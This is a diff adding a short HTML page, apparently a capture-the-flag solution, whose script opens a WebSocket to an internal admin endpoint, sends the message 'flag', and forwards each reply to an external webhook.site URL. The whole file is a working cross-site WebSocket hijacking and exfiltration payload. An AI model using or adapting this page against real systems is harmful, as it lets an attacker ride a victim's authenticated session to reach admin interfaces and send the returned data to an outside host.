@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html>
+    <body>
+        <script>
+            const targetWS = "ws://web:8080/admin/ws";
+            const webhook = "http://webhook.site/4d1ac09d-4e29-4d74-9705-cf1953be8629"
+
+            const ws = new WebSocket(targetWS);
+
+            ws.onopen = () => ws.send("flag");
+
+            ws.onmessage = event => fetch(webhook + "?data=" + encodeURIComponent(event.data));
+
+        </script>
+    </body>
+</html>
